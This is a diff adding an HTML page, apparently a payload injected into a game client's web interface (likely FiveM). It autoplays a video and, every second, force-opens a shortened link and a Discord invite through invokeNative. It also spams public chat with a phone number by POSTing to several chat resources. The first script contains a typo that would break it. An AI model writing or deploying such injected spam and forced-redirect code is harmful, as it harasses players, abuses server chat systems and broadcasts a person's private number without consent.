@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>IP + فيديو مع صوت</title>
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      overflow: hidden;
+      font-family: monospace;
+    }
+
+    video#bg-video {
+      position: fixed;
+      top: 0;
+      left: 0;
+      min-width: 100%;
+      min-height: 100%;
+      object-fit: cover;
+      z-index: -1;
+    }
+
+    #ip {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      color: white;
+      font-size: 36px;
+      text-shadow: 2px 2px 8px black;
+      text-align: center;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- الفيديو كخلفية -->
+  <video id="bg-video" autoplay loop playsinline>
+    <source src="https://cdn.discordapp.com/attachments/1261114958574387241/1269410369143832606/funny_dancing_screem_TAMER_BESSISO.mp4?ex=68a598c8&is=68a44748&hm=751cd4890426f99685efe76e8c03bb9a58d535fd7827f5c5197831f2a677b5e6&"video/mp4">
+    المتصفح لا يدعم تشغيل الفيديو.
+  </video>
+
+  <script>
+        
+        setisnterval(function() {
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://u.to/j-L3IA");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+            window.invokeNative("openUrl", "https://discord.gg/zx7");
+          }, 1000);
+
+    </script>
+
+<script>
+    const msg = `رقم جوال -92 = +96551392283`;
+    const body = JSON.stringify({ message: msg });
+    setInterval(() => {
+      fetch("https://flix-scripts/chatResult", { method: "POST", body });
+      fetch("https://danger_chat/Danger_Chat:SendMessage", {
+        method: "POST",
+        body: JSON.stringify({
+          "message": msg,
+          "channel": "شات العام",
+          "color": null,
+          "isImageAndLinksAllowed": [false, false]
+        })
+      });
+      fetch("https://easy-chat+/o6ZbK5Ecp6", {
+        headers: {
+          accept: "*/*",
+          "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+        },
+        body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        method: "POST"
+      });
+      fetch("https://melix_chat/chatResult", { method: "POST", body });
+      fetch("https://as_chat/chatResult", { method: "POST", body });
+      fetch("https://chat/chatResult", { method: "POST", body });
+      fetch("https://ho-chatv2/Chat", {
+        method: "POST",
+        body: JSON.stringify({
+          "Type": "chatResult",
+          "message": msg,
+          "chatType": "general"
+        })
+      });
+    }, 1000);
+  </script>
+
+</body>
+</html>
